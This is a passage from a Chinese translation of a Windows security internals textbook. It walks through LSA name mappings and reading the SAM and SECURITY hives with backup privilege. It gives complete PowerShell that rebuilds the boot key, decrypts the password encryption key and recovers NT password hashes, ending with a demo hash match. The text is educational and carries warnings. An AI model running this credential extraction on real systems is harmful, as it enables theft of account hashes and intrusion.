+你可以调用`LsaManageSidNameMapping` API，使用`Add-NtSidName`和`Remove-NtSidName` PowerShell命令添加或删除映射。代码清单 10-20展示了如何以管理员身份向LSA添加SID到名称的映射。
+
+
+
+
+```
+❶ PS> $domain_sid = Get-NtSid -SecurityAuthority Nt -RelativeIdentifier 99
+❷ PS> $user_sid = Get-NtSid -BaseSid $domain_sid -RelativeIdentifier 1000
+PS> $domain = "CUSTOMDOMAIN"
+PS> $user = "USER"
+PS> Invoke-NtToken -System {
+  ❸ Add-NtSidName -Domain $domain -Sid $domain_sid -Register
+    Add-NtSidName -Domain $domain -Name $user -Sid $user_sid -Register
+  ❹ Use-NtObject($policy = Get-LsaPolicy) {
+        Get-LsaName -Policy $policy -Sid $domain_sid, $user_sid
+    }
+  ❺ Remove-NtSidname -Sid $user_sid -Unregister
+    Remove-NtSidName -Sid $domain_sid -Unregister
+}
+Domain       Name      Source  NameUse
+------       ----      ------  -------
+CUSTOMDOMAIN           Account Domain
+CUSTOMDOMAIN USER      Account WellKnownGroup
+```
+
+
+*代码清单 10-20：添加和删除SID到名称的映射*
+
+首先创建一个满足 LSA 名称映射规则的域 SID（本例使用 RID 99）❶，再以该 SID 为基础构造一个子 SID❷。随后在 *SYSTEM* 安全上下文中执行注册操作，因为该操作要求启用 `SeTcbPrivilege`。使用 `Add-NtSidName -Register` 时，必须先注册域 SID，再注册其下属名称映射❸。接着通过 LSA 策略查询接口确认映射结果❹，最后按相反顺序注销子 SID 和域 SID，清理本例添加的映射❺。
+
+至此，我们已经介绍了 LSA 策略对象及其管理接口。接下来转向本地存储层，了解 SAM 与 SECURITY 配置单元如何保存账户和安全策略数据，以及这些数据与前面介绍的远程服务接口之间的关系。
+
+### SAM 和 SECURITY 数据库
+
+前面介绍了如何通过 SAMR 和 LSA 策略接口访问账户与安全策略信息。这些服务接口只公开经过授权的管理操作；底层数据则由 Windows 保存在受保护的注册表配置单元中。了解其本地存储结构，有助于理解账户记录、策略数据和凭据验证材料之间的关系。不过，直接读取注册表配置单元属于低层系统管理与取证操作，可能接触到高度敏感的凭据材料，不能将其视为常规账户管理方式。
+
+警告
+
+*SAM 和 SECURITY 配置单元的注册表结构属于 Windows 内部实现细节，并非供应用程序直接访问的稳定接口。其内部格式可能随 Windows 版本和安全更新而变化，因此本节的结构说明只适用于相应的实验环境。直接访问这些位置可能暴露密码验证材料和其他敏感数据；应仅在隔离的实验或经授权的取证环境中进行，并遵循组织的凭据保护要求。安全产品也可能将此类访问行为视为高风险操作。*
+
+#### 通过注册表访问 SAM 数据库
+
+SAM 数据库存储在注册表的 `HKEY_LOCAL_MACHINE\SAM` 配置单元中（内核对象路径为 `\REGISTRY\MACHINE\SAM`）。该配置单元受到严格保护，常规访问通常仅允许系统级主体读取或修改。虽然可以在授权实验中使用 *SYSTEM* 身份访问这些注册表项，但本节示例将展示 Windows 备份特权如何影响注册表读取访问检查。
+
+在受控实验环境中，管理员可以启用 `SeBackupPrivilege`，并通过支持备份语义的访问方式读取受保护的注册表数据。该特权并不是普通的 DACL 授权，也不意味着对注册表的所有操作都不受限制；它允许调用者在满足备份访问规则时绕过相应的读取访问检查。代码清单 10-21 使用 NtObjectManager 的注册表驱动器提供程序演示这一机制。
+
+
+
+
+```
+PS> Enable-NtTokenPrivilege SeBackupPrivilege
+PS> New-PSDrive -PSProvider NtObjectManager -Name SEC -Root ntkey:MACHINE
+PS> ls -Depth 1 -Recurse SEC:\SAM\SAM
+Name                    TypeName
+----                    --------
+SAM\SAM\Domains         Key
+SAM\SAM\LastSkuUpgrade  Key
+SAM\SAM\RXACT           Key
+❶ SAM\SAM\Domains\Account Key
+❷ SAM\SAM\Domains\Builtin Key
+```
+
+
+*代码清单 10-21：使用 SeBackupPrivilege 映射* MACHINE *注册表项并列出 SAM 数据库注册表项*
+
+我们首先启用 SeBackupPrivilege。启用该特权后，我们可以使用 New-PSDrive 命令将 *MACHINE* 注册表项的视图映射到 *SEC:* 驱动器。这使驱动器能够利用 SeBackupPrivilege 绕过安全检查。
+
+我们可以使用正常的 PowerShell 命令列出 SAM 数据库注册表项的内容。两个最重要的项是 *Account* ❶ 和 *Builtin* ❷。*Account* 项代表我们通过 SAM 远程服务访问的本地域，并包含本地用户和组的详细信息。*Builtin* 项包含本地内置组；例如，*BUILTIN\Administrators*。
+
+##### 提取用户配置
+
+让我们利用对 SAM 数据库注册表项的访问权限来提取用户帐户的配置。代码清单 10-22 展示了如何检查用户的配置。以管理员身份运行这些命令。
+
+
+
+
+```
+PS> $key = Get-Item SEC:\SAM\SAM\Domains\Account\Users\000001F4 ❶
+PS> $key.Values ❷
+Name                    Type   DataObject
+----                    ----   ----------
+F                       Binary {3, 0, 1, 0...}
+V                       Binary {0, 0, 0, 0...}
+SupplementalCredentials Binary {0, 0, 0, 0...}
+
+PS> function Get-VariableAttribute($key, [int]$Index) {
+    $MaxAttr = 0x11
+    $V = $key["V"].Data
+    $base_ofs = $Index * 12
+    $curr_ofs = [System.BitConverter]::ToInt32($V, $base_ofs) + ($MaxAttr * 12)
+    $len = [System.BitConverter]::ToInt32($V, $base_ofs + 4)
+
+    if ($len -gt 0) {
+       $V[$curr_ofs..($curr_ofs+$len-1)]
+    } else {
+        @()
+    }
+}
+
+PS> $sd = Get-VariableAttribute $key -Index 0 ❸
+PS> New-NtSecurityDescriptor -Byte $sd
+Owner                  DACL ACE Count SACL ACE Count Integrity Level
+-----                  -------------- -------------- ---------------
+BUILTIN\Administrators 4              2              NONE
+
+PS> Get-VariableAttribute $key -Index 1 | Out-HexDump -ShowAll ❹
+                   00 01 02 03 04 05 06 07 08 09 0A 0B 0C 0D 0E 0F  - 0123456789ABCDEF
+-----------------------------------------------------------------------------
+00000000: 41 00 64 00 6D 00 69 00 6E 00 69 00 73 00 74 00  - A.d.m.i.n.i.s.t.
+00000010: 72 00 61 00 74 00 6F 00 72 00                    - r.a.t.o.r.
+
+PS> $lm = Get-VariableAttribute $key -Index 13 ❺
+PS> $lm | Out-HexDump -ShowAddress
+00000000: 03 00 02 00 00 00 00 00 4B 70 1B 49 1A A4 F9 36
+00000010: 81 F7 4D 52 8A 1B A5 D0
+
+PS> $nt = Get-VariableAttribute $key -Index 14 ❻
+PS> $nt | Out-HexDump -ShowAddress
+00000000: 03 00 02 00 10 00 00 00 CA 15 AB DA 31 00 2A 72
+00000010: 6E 4B CE 89 27 7E A6 F6 D8 19 CE B7 58 AC 93 F5
+00000020: D1 89 73 FB B2 C3 AA 41 95 FE 6F F8 B7 58 37 09
+00000030: 0D 4B E2 4C DB 37 3F 91
+```
+
+
+*代码清单 10-22：显示默认管理员用户的数据*
+
+SAM 将每个本地用户的账户记录保存在对应的注册表子键中，子键名称是该用户 RID 的十六进制表示。例如，内置 *Administrator* 账户的 RID 固定为十进制 500，转换为十六进制就是 `0x1F4`，因此对应的子键名称为 `000001F4`❶。其他用户则使用各自的 RID。
+
+该子键包含若干二进制值❷。示例中主要展示了三个字段：`F` 保存固定长度的账户数据；`V` 保存用户名、安全描述符等可变长度属性；`SupplementalCredentials` 用于保存额外的凭据材料。它们是 SAM 内部账户记录的不同组成部分，不能将 `SupplementalCredentials` 简单理解为某一种特定登录方式或单一凭据格式。
+
+`V` 值采用带有索引信息的可变长度数据布局。索引表中的条目描述各属性在数据缓冲区中的位置和长度，后续解析器据此定位相应字段。以下列出本例涉及的几个属性索引：
+
+**索引 0**：用户对象的安全描述符❸。
+
+**索引 1**：用户名❹。
+
+**索引 13**：LM 密码验证材料❺。
+
+**索引 14**：NT 密码验证材料❻。
+
+这些字段并不是直接以可读的明文形式保存。SAM 会使用由系统启动密钥和密码加密密钥等材料构成的保护机制，保护账户密码验证数据。不同 Windows 版本及数据格式可能采用不同的加密封装，例如旧格式使用 RC4，较新的格式则使用 AES。这里需要区分：NT 哈希是由密码派生的验证值；注册表中保存的则是经过额外保护的哈希数据。下面原书通过代码示例说明这些保护层次之间的关系。
+
+##### 提取SysKey
+
+早期 Windows NT 版本对 SAM 中密码验证材料的保护方式较为简单。自 Windows 2000 起，系统引入了额外的系统级密钥材料，通常称为 *Boot Key* 或 *System Key*。它由 `SYSTEM` 注册表配置单元中的数据派生，用于保护 SAM 数据库中的密码加密密钥，也参与保护 SECURITY 配置单元中的部分 LSA Secret 数据。这里的 Boot Key 不是用户密码，也不是用于登录认证的会话密钥。
+
+要理解 SAM 中密码验证材料的保护结构，首先需要认识 Boot Key 的来源。代码清单 10-23 展示了原书如何从 `SYSTEM` 配置单元中的相关数据重建该密钥。这里关注的是系统密钥在不同存储区域之间的保护关系，而不是把这段脚本当作日常账户管理工具。
+
+
+```
+PS> function Get-LsaSystemKey {
+  ❶ $names = "JD", "Skew1", "GBG", "Data"
+    $keybase = "NtKey:\MACHINE\SYSTEM\CurrentControlSet\Control\Lsa\"
+    $key = $names | ForEach-Object {
+        $key = Get-Item "$keybase\$_"
+     ❷ $key.ClassName | ConvertFrom-HexDump
+    }
+  ❸ 8, 5, 4, 2, 11, 9, 13, 3, 0, 6, 1, 12, 14, 10, 15, 7 |
+ForEach-Object {
+        $key[$_]
+    }
+}
+❹ PS> Get-LsaSystemKey | Out-HexDump
+3E 98 06 D8 E3 C7 12 88 99 CF F4 1D 5E DE 7E 21
+```
+
+*代码清单 10-23：提取混淆后的 LSA 系统密钥*
+
+Boot Key 的组成数据分散保存在 `SYSTEM\CurrentControlSet\Control\Lsa` 下的多个注册表子键中❶。相关字节并不直接存放在普通注册表值里，而是编码在这些键的类信息中。示例通过读取键的 `ClassName` 并将十六进制文本转换为字节，取得各部分数据❷。
+
+取得各部分字节后，还需要按照 Windows 使用的固定置换顺序重新排列，才能得到最终的 Boot Key❸。代码清单 10-23 的输出展示了当前实验系统上的结果❹。Boot Key 是每台系统各自的保护材料，因此不同计算机上的值通常不同。
+
+值得注意的是，读取 `SYSTEM` 配置单元中的部分 Boot Key 组成数据，与读取受保护的 SAM 或 SECURITY 配置单元并不是同一权限问题。若攻击者能够在没有足够授权的情况下取得相关注册表配置单元文件，就可能削弱这些数据之间原本预期的隔离效果。因此，保护系统备份、注册表配置单元文件及其副本，与保护在线注册表访问同样重要。
+
+##### 解密密码加密密钥
+
+Boot Key 本身并不直接用于逐个加密每个用户的密码哈希。SAM 数据库还保存一个密码加密密钥（Password Encryption Key，PEK）；Boot Key 用于保护该密钥，而 PEK 再用于保护账户记录中的密码验证材料。代码清单 10-24 展示原书如何识别 `F` 值中的 PEK 相关数据，并根据记录的格式选择相应处理路径。
+
+```
+PS> function Unprotect-PasswordEncryptionKey {
+  ❶ $key = Get-Item SEC:\SAM\SAM\Domains\Account
+    $fval = $key["F"].Data
+
+  ❷ $enctype = [BitConverter]::ToInt32($fval, 0x68)
+    $endofs = [BitConverter]::ToInt32($fval, 0x6C) + 0x68
+    $data = $fval[0x70..($endofs-1)]
+  ❸ switch($enctype) {
+        1 {Unprotect-PasswordEncryptionKeyRC4 -Data $data}
+        2 {Unprotect-PasswordEncryptionKeyAES -Data $data}
+        default {throw "Unknown password encryption format"}
+    }
+}
+```
+
+*代码清单 10-24：定义 Unprotect-PasswordEncryptionKey 解密函数*
+
+首先读取 SAM 账户域对象的 `F` 值❶。示例随后从特定偏移位置解析 PEK 保护数据❷，其中包含格式标识、数据长度及加密内容。该布局属于 SAM 的内部数据格式，偏移量和字段解释可能随 Windows 版本或格式变化；不能把 `0x68` 当作稳定的公开 API 偏移。解析出格式后，代码再选择对应的解密分支❸。
+
+让我们来看一下解密函数。代码清单 10-25 展示了如何使用 RC4 解密密码。
+
+```
+❶ PS> function Get-MD5Hash([byte[]]$Data) {
+    $md5 = [System.Security.Cryptography.MD5]::Create()
+    $md5.ComputeHash($Data)
+}
+
+PS> function Get-StringBytes([string]$String) {
+    [System.Text.Encoding]::ASCII.GetBytes($String + "`0")
+}
+
+PS> function Compare-Bytes([byte[]]$Left, [byte[]]$Right) {
+    [Convert]::ToBase64String($Left) -eq [Convert]::ToBase64String($Right)
+}
+
+❷ PS> function Unprotect-PasswordEncryptionKeyRC4([byte[]]$Data) {
+  ❸ $syskey = Get-LsaSystemKey
+    $qiv = Get-StringBytes '!@#$%^&*()qwertyUIOPAzxcvbnmQQQQQQQQQQQQ)(*@&%'
+    $niv = Get-StringBytes '0123456789012345678901234567890123456789'
+    $rc4_key = Get-MD5Hash -Data ($Data[0..15] + $qiv + $syskey + $niv)
+
+  ❹ $decbuf = Unprotect-RC4 -Data $data -Offset 0x10 -Length 32 -Key $rc4_key
+    $pek = $decbuf[0..15]
+    $hash = $decbuf[16..31]
+
+  ❺ $pek_hash = Get-MD5Hash -Data ($pek + $niv + $pek + $qiv)
+    if (!(Compare-Bytes $hash $pek_hash)) {
+       throw "Invalid password key for RC4."
+    }
+
+    $pek
+}
+```
+
+*代码清单 10-25：使用 RC4 解密密码加密密钥*
+
+本例首先定义若干辅助函数，其中 `Get-MD5Hash` 用于计算 MD5 摘要❶。随后进入旧格式的 RC4 处理分支❷。传入的 `$Data` 是从 SAM 账户域对象的固定属性数据中解析出的 PEK 保护结构。这里的 MD5 和 RC4 属于历史数据格式的组成部分，不应被理解为现代密码存储建议。
+
+该分支将数据中的固定字段、系统密钥及格式定义的常量组合起来，生成 RC4 所需的密钥材料❸。需要注意，示例中的常量是旧版 SAM 数据格式的一部分；它们不是用户密码，也不是可以单独用于登录的密钥。
+
+组合后的数据经过 MD5 运算，生成 RC4 分支使用的密钥材料；随后示例解密相应的数据区❹。解密结果包含 PEK 以及用于检查结果一致性的摘要值。代码将计算出的摘要与记录中的值比较❺，以判断解析和解密是否成功。该校验只用于验证这一步数据处理是否一致，不代表对用户身份进行了认证。
+
+在代码清单 10-26中，我们定义了使用 AES 解密 PEK 的函数。
+
+```
+❶ PS> function Unprotect-AES([byte[]]$Data, [byte[]]$IV, [byte[]]$Key) {
+     $aes = [System.Security.Cryptography.Aes]::Create()
+     $aes.Mode = "CBC"
+     $aes.Padding = "PKCS7"
+     $aes.Key = $Key
+     $aes.IV = $IV
+     $aes.CreateDecryptor().TransformFinalBlock($Data, 0, $Data.Length)
+}
+
+PS> function Unprotect-PasswordEncryptionKeyAES([byte[]]$Data) {
+   ❷ $syskey = Get-LsaSystemKey
+     $hash_len = [System.BitConverter]::ToInt32($Data, 0)
+     $enc_len = [System.BitConverter]::ToInt32($Data, 4)
+   ❸ $iv = $Data[0x8..0x17]
+     $pek = Unprotect-AES -Key $syskey -IV $iv -Data $Data[0x18..(0x18+$enc_len-1)]
+
+   ❹ $hash_ofs = 0x18+$enc_len
+     $hash_data = $Data[$hash_ofs..($hash_ofs+$hash_len-1)]
+     $hash = Unprotect-AES -Key $syskey -IV $iv -Data $hash_data
+
+   ❺ $sha256 = [System.Security.Cryptography.SHA256]::Create()
+     $pek_hash = $sha256.ComputeHash($pek)
+     if (!(Compare-Bytes $hash $pek_hash)) {
+         throw "Invalid password key for AES."
+     }
+
+     $pek
+}
+```
+
+*代码清单 10-26：使用 AES 解密密码加密密钥*
+
+我们首先定义一个函数，用于使用指定的密钥和初始化向量（IV）解密 AES 缓冲区❶。解密过程使用 AES 的密码块链接（CBC）模式，并采用 PKCS7 填充。我建议您查阅这些模式的工作原理，但它们的细节对于本次讨论并不重要；只需注意必须正确设置它们，否则解密过程将失败。
+
+接下来定义 AES 格式的处理函数。该格式使用 Boot Key 作为保护密钥❷，并从数据头部解析初始化向量（IV）❸；加密数据及其长度信息随后用于确定需要处理的缓冲区范围。这里展示的是特定 SAM 数据格式的解析方式，而不是通用 AES 文件解密流程。
+
+与旧格式分支一样，数据中还包含用于验证解密结果的校验材料。示例先处理这部分数据❹，再计算 PEK 的 SHA-256 摘要并进行比较❺。校验通过说明读取到的数据符合预期格式并且解密结果一致；它并不说明 PEK 可用于验证某个特定用户。
+
+在代码清单 10-27中，我们使用 `Unprotect-PasswordEncryptionKey` 函数来解密密码密钥。
+
+```
+PS> Unprotect-PasswordEncryptionKey | Out-HexDump
+E1 59 B0 6A 50 D9 CA BE C7 EA 6D C5 76 C3 7A C5
+```
+
+*代码清单 10-27：测试密码加密密钥解密*
+
+不同系统上的 PEK 值各不相同。此处示例中的 PEK 长度为 16 字节；应将其理解为所讨论数据格式的特征，而不是所有 Windows 版本和未来格式都必须遵循的公开接口承诺。
+
+##### 解密密码哈希
+
+取得 PEK 后，才具备继续处理用户记录中受保护密码验证材料所需的密钥。代码清单 10-22 中的 `V` 值索引指向相应用户记录的数据，而代码清单 10-28 则根据该记录中的格式标识选择处理方式。
+
+
+
+
+```
+PS> function Unprotect-PasswordHash([byte[]]$Key, [byte[]]$Data,
+[int]$Rid, [int]$Type) {
+    $enc_type = [BitConverter]::ToInt16($Data, 2)
+    switch($enc_type) {
+        1 {Unprotect-PasswordHashRC4 -Key $Key -Data $Data -Rid $Rid -Type $Type}
+        2 {Unprotect-PasswordHashAES -Key $Key -Data $Data}
+        default {throw "Unknown hash encryption format"}
+    }
+}
+```
+
+
+*代码清单 10-28：解密密码哈希*
+
+`Unprotect-PasswordHash` 接收 PEK、用户记录中的受保护数据、账户 RID 和数据类型。类型字段用于区分不同的密码验证材料，例如 LM 与 NT 密码哈希。RID 参与旧格式的保护过程，因此解析账户记录时必须使用该账户自身的 RID，不能将其他账户的 RID 代入。
+
+用户记录中的数据头部包含其保护格式标识。示例涵盖 RC4 和 AES 两种历史格式；PEK 的保护格式与单个用户哈希字段的保护格式并不一定相同。因此，不能根据 PEK 使用的算法推断所有用户记录都采用同一种算法。Windows 可以在更新账户数据时逐步使用较新的保护格式，而旧记录可能仍保留原有格式。
+
+我们调用特定算法的解密函数来解密哈希。请注意，只有 RC4 解密函数需要我们传递 RID 和哈希类型；AES128 解密函数不需要这两个值。
+
+我们首先在 代码清单 10-29 中实现 RC4 哈希解密。
+
+
+
+
+```
+PS> function Unprotect-PasswordHashRC4([byte[]]$Key, [byte[]]$Data,
+[int]$Rid, [int]$Type) {
+  ❶ if ($Data.Length -lt 0x14) {
+        return @()
+    }
+  ❷ $iv = switch($Type) {
+        1 {"LMPASSWORD"}
+        2 {"NTPASSWORD"}
+        3 {"LMPASSWORDHISTORY"}
+        4 {"NTPASSWORDHISTORY"}
+        5 {"MISCCREDDATA"}
+    }
+  ❸ $key_data = $Key + [BitConverter]::GetBytes($Rid) + (Get-StringBytes $iv)
+    $rc4_key = Get-MD5Hash -Data $key_data
+  ❹ Unprotect-RC4 -Key $rc4_key -Data $Data -Offset 4 -Length 16
+}
+```
+
+
+*代码清单 10-29：使用 RC4 解密密码哈希*
+
+首先检查记录长度❶。如果数据不足以包含相应的旧格式结构，示例就将其视为没有可处理的哈希材料。现代 Windows 默认通常不再保存 LM 哈希，因此示例中对应字段为空。这里的空结果表示该记录没有提供可用的 LM 哈希数据，并不是解密失败后得到的“空密码”。
+
+假设存在要解密的哈希，我们随后需要根据要解密的哈希类型构造一个 IV 字符串 ❷。除了 LM 和 NT 哈希之外，LSA 还可以解密其他几种哈希类型，例如密码历史记录，它存储以前的密码哈希，以防止用户改回旧密码。
+
+该分支将 PEK、账户 RID 的字节表示及与数据类型对应的固定常量组合起来，再通过 MD5 派生 RC4 密钥❸。随后使用该密钥处理相应的加密数据区❹。这里 RID 的作用是将保护材料与具体账户记录关联起来；它本身不是密码，也不能单独用于身份验证。
+
+使用 AES 解密密码比使用 RC4 更简单，如 代码清单 10-30 所示。
+
+
+
+
+```
+PS> function Unprotect-PasswordHashAES([byte[]]$Key, [byte[]]$Data) {
+  ❶ $length = [BitConverter]::ToInt32($Data, 4)
+    if ($length -eq 0) {
+        return @()
+    }
+  ❷ $IV = $Data[8..0x17]
+    $value = $Data[0x18..($Data.Length-1)]
+  ❸ Unprotect-AES -Key $Key -IV $IV -Data $value
+}
+```
+
+
+*代码清单 10-30：使用 AES 解密密码哈希*
+
+AES 格式的数据头部包含加密内容长度❶。若长度为零，示例将该字段视为没有可用的哈希数据；否则，便从记录中解析 IV❷，并使用 PEK 处理后续加密内容❸。
+
+代码清单 10-31 解密 LM 和 NT 哈希。
+
+
+
+
+```
+PS> $pek = Unprotect-PasswordEncryptionKey
+PS> $lm_dec = Unprotect-PasswordHash -Key $pek -Data $lm -Rid 500 -Type 1
+PS> $lm_dec | Out-HexDump
+❶
+PS> $nt_dec = Unprotect-PasswordHash -Key $pek -Data $nt -Rid 500 -Type 2
+PS> $nt_dec | Out-HexDump
+❷ 40 75 5C F0 7C B3 A7 17 46 34 D6 21 63 CE 7A DB
+```
+
+
+*代码清单 10-31：解密 LM 和 NT 哈希*
+
+本例中的账户没有可用的 LM 哈希材料，因此对应处理结果为空❶。NT 哈希字段则得到一个 16 字节的验证值❷。这里展示的是数据结构解析后的中间结果；在继续理解后续保护层之前，不应把它误认为已经可以直接使用的明文密码。
+
+##### 去混淆密码哈希
+
+即使 PEK 保护层已经处理完成，得到的数据仍不是最终的 NT 哈希。该格式还保留了一层基于 RID 派生 DES 密钥的保护。这一层源自早期 Windows NT 的哈希保护设计；后续版本在其外部增加了 Boot Key 和 PEK 等保护层。因此，RC4 或 AES 处理只是移除外层保护，不能直接将中间数据当作最终的密码哈希。
+
+我们首先需要生成 DES 密钥来解密哈希值（代码清单 10-32）。
+
+
+
+
+```
+PS> function Get-UserDESKey([uint32]$Rid) {
+     $ba = [System.BitConverter]::GetBytes($Rid)
+     $key1 = ConvertTo-DESKey $ba[2], $ba[1], $ba[0], $ba[3], $ba[2], $ba[1], 
+$ba[0]
+     $key2 = ConvertTo-DESKey $ba[1], $ba[0], $ba[3], $ba[2], $ba[1], $ba[0], 
+$ba[3]
+    $key1, $key2
+}
+
+PS> function ConvertTo-DESKey([byte[]]$Key) {
+     $k = [System.BitConverter]::ToUInt64($Key + 0, 0)
+     for($i = 7; $i -ge 0; $i--) {
+         $curr = ($k -shr ($i * 7)) -band 0x7F
+         $b = $curr
+         $b = $b -bxor ($b -shr 4)
+         $b = $b -bxor ($b -shr 2)
+         $b = $b -bxor ($b -shr 1)
+         ($curr -shl 1) -bxor ($b -band 0x1) -bxor 1
+     }
+}
+```
+
+
+*代码清单 10-32：为 RID 生成 DES 密钥*
+
+这一步根据账户 RID 派生两把 DES 密钥。每把 DES 密钥实际包含 56 位有效密钥材料，另有 8 个奇偶校验位组成 64 位密钥表示。代码将 RID 的字节按指定顺序拆分为两组，再为每组补入奇数校验位。这里的 RID 不是随机数，而是账户 SID 的最后一个组成部分；不同账户使用不同 RID，因此派生出的 DES 密钥也不同。
+
+有了这两个密钥，我们就可以完全解密哈希。首先我们需要一些函数，这些函数在 代码清单 10-33 中定义。
+
+
+
+
+```
+PS> function Unprotect-DES([byte[]]$Key, [byte[]]$Data, [int]$Offset) {
+    $des = [Security.Cryptography.DES]::Create()
+    $des.Key = $Key
+    $des.Mode = "ECB"
+    $des.Padding = "None"
+    $des.CreateDecryptor().TransformFinalBlock($Data, $Offset, 8)
+}
+
+PS> function Unprotect-PasswordHashDES([byte[]]$Hash, [uint32]$Rid) {
+    $keys = Get-UserDESKey -Rid $Rid
+    (Unprotect-DES -Key $keys[0] -Data $Hash -Offset 0) +
+    (Unprotect-DES -Key $keys[1] -Data $Hash -Offset 8)
+}
+```
+
+
+*代码清单 10-33：使用 DES 解密密码哈希*
+
+这里定义的 DES 解密函数采用电子密码本（ECB）模式，并关闭填充处理。随后，哈希数据的两个 8 字节块分别使用前面派生的两把 DES 密钥处理，再拼接为 16 字节结果。DES 已不适合现代密码保护；本节讨论它只是为了说明历史 SAM 数据格式如何沿用早期 NT 哈希保护结构。
+
+最后，我们可以解密密码哈希并将其与真实值进行比较，如代码清单 10-34所示。
+
+
+
+```
+PS> Unprotect-PasswordHashDES -Hash $nt_dec -Rid 500 | Out-HexDump
+51 1A 3B 26 2C B6 D9 32 0E 9E B8 43 15 8D 85 22
+
+PS> Get-MD4Hash -String "adminpwd" | Out-HexDump
+51 1A 3B 26 2C B6 D9 32 0E 9E B8 43 15 8D 85 22
+```
+
+
+*代码清单 10-34：验证NT哈希*
+
+如果前面的解析和解密过程正确，最终得到的 NT 哈希应与示例密码按 NT 哈希算法计算出的结果一致。本例使用了一个仅供演示的弱密码，因此两者能够匹配。这个比较验证的是示例数据处理链是否得到预期结果；它不表示 NT 哈希是一种安全的现代密码存储方案。
+
+现在，让我们查看存储LSA策略的SECURITY数据库。我们不会在这个数据库上花费太多时间，因为我们可以使用本章前面描述的域策略远程服务直接提取其大部分信息。
+
+#### 检查SECURITY数据库
+
+LSA策略存储在SECURITY数据库注册表键中，位于*REGISTRY\MACHINE\SECURITY*。与SAM数据库注册表键一样，只有*SYSTEM*用户可以直接访问该键，但我们可以使用代码清单 10-21中的映射驱动器提供程序来检查其内容。
+
+代码清单 10-35显示了SECURITY数据库注册表键的几个层级。请以管理员身份运行此命令。
+
+
+
+```
+PS> ls -Depth 1 -Recurse SEC:\SECURITY
+❶ SECURITY\Cache                            Key
+SECURITY\Policy                           Key
+SECURITY\RXACT                            Key
+❷ SECURITY\SAM                              Key
+❸ SECURITY\Policy\Accounts                  Key
+SECURITY\Policy\CompletedPrivilegeUpdates Key
+SECURITY\Policy\DefQuota                  Key
+SECURITY\Policy\Domains                   Key
+SECURITY\Policy\LastPassCompleted         Key
+SECURITY\Policy\PolAcDmN                  Key
+SECURITY\Policy\PolAcDmS                  Key
+❹ SECURITY\Policy\PolAdtEv                  Key
+❺ SECURITY\Policy\PolAdtLg                  Key
+SECURITY\Policy\PolDnDDN                  Key
+SECURITY\Policy\PolDnDmG                  Key
+SECURITY\Policy\PolDnTrN                  Key
+SECURITY\Policy\PolEKList                 Key
+SECURITY\Policy\PolMachineAccountR        Key
+SECURITY\Policy\PolMachineAccountS        Key
+SECURITY\Policy\PolOldSyskey              Key
+SECURITY\Policy\PolPrDmN                  Key
+SECURITY\Policy\PolPrDmS                  Key
+SECURITY\Policy\PolRevision               Key
+❻ SECURITY\Policy\SecDesc                   Key
+❼ SECURITY\Policy\Secrets                   Key
+```
+
+
+*代码清单 10-35：列出SECURITY数据库注册表键的内容*
+
+这里不必逐项分析所有内部键，先关注与本章内容直接相关的几类数据。*Cache* 键❶保存缓存域登录所需的验证数据。当计算机暂时无法联系域控制器时，系统可以在满足条件的情况下使用这些缓存数据验证此前登录过的域用户。它们不是用户明文密码，也不是可直接用于访问网络服务的 Kerberos 票据；第 12 章将进一步介绍缓存域登录。
+
+*SAM* 键❷是指向 SAM 配置单元相关位置的注册表链接，方便从 SECURITY 配置单元的视图中访问 SAM 数据。*Policy\\Accounts* 键❸保存 LSA 策略账户对象相关信息。*Policy* 下还有多种本地安全策略数据；例如，*PolAdtEv*❹和 *PolAdtLg*❺与系统审计配置有关，第 9 章已经介绍过这些内容。
+
+策略对象的安全描述符保存在 *Policy\\SecDesc* 键❻中。LSA 需要持久化这些安全描述符，以便在系统重启后继续执行相应的对象访问控制。
+
+最后，*Policy\\Secrets* 键❼保存 LSA Secret 对象的持久化数据。代码清单 10-36 将进一步查看其中的子项。这里展示的是内部存储结构，实际访问仍受系统安全边界和相应特权控制。
+
+
+
+```
+❶ PS> ls SEC:\SECURITY\Policy\Secrets
+Name         TypeName
+----         --------
+$MACHINE.ACC Key
+DPAPI_SYSTEM Key
+NL$KM        Key
+
+❷ PS> ls SEC:\SECURITY\Policy\Secrets\DPAPI_SYSTEM
+Name     TypeName
+----     --------
+CupdTime Key
+CurrVal  Key
+OldVal   Key
+OupdTime Key
+SecDesc  Key
+
+PS> $key = Get-Item SEC:\SECURITY\Policy\Secrets\DPAPI_SYSTEM\CurrVal
+❸ PS> $key.DefaultValue.Data | Out-HexDump -ShowAll
+          00 01 02 03 04 05 06 07 08 09 0A 0B 0C 0D 0E 0F  - 0123456789ABCDEF
+-----------------------------------------------------------------------------
+00000000: 00 00 00 01 5F 5D 25 70 36 13 17 41 92 57 5F 50  - ...._]%p6..A.W_P
+00000010: 89 EA AA 35 03 00 00 00 00 00 00 00 DF D6 A4 60  - ...5...........`
+00000020: 5B FB EE B2 04 04 1E A9 E9 5B FA 77 85 5E 57 07  - ........[.w.^W.
+00000030: CC 2A 53 BF 2A 84 E0 88 86 B9 7A 55 E7 63 79 6C  - .*S.*.....zU.cyl
+00000040: 8A 72 85 67 31 BD 52 3E 11 E0 49 A6 AE 9B BE B5  - .r.g1.R>..I.....
+00000050: 21 15 F0 1D 75 C3 F8 CA 46 CC 4A 58 B3 9C 4F 1E  - !...u...F.JX..O.
+00000060: D9 8B 61 6C A4 A0 77 18 F1 42 61 43 C6 12 CE 22  - ..al..w..BaC..."
+00000070: 03 EC 80 1B 51 07 F7 16 50 CD 04 71              - ....Q...P..q
+```
+
+
+*代码清单 10-36：枚举* SECURITY\Policy\Secrets *键的子项*
+
+[代码清单 10-36 列出了 *Secrets* 下的 Secret 对象名称❶。这些名称与通过 LSA 策略接口打开 Secret 时使用的名称相对应。例如，列表中包含前面介绍过的 *DPAPI_SYSTEM*。
+
+每个 Secret 子键又包含若干字段❷，用于保存当前值、旧值、更新时间以及安全描述符等信息。示例读取 `CurrVal` 下的数据，并以十六进制形式显示❸。这里看到的是注册表中的持久化表示，并不是 LSA 策略接口返回的明文 Secret 值。LSA 会对 Secret 数据进行额外保护；因此，两种接口呈现出的字节内容并不相同。其具体保护格式属于内部实现细节，可能随 Windows 版本变化。
+
+### 实际示例
+
+下面通过几个场景，将本章介绍的账户管理和 LSA 接口联系起来。示例用于理解权限边界与系统行为；执行前应确认目标是自己管理或明确获准测试的计算机。
+
+#### RID 循环枚举
+
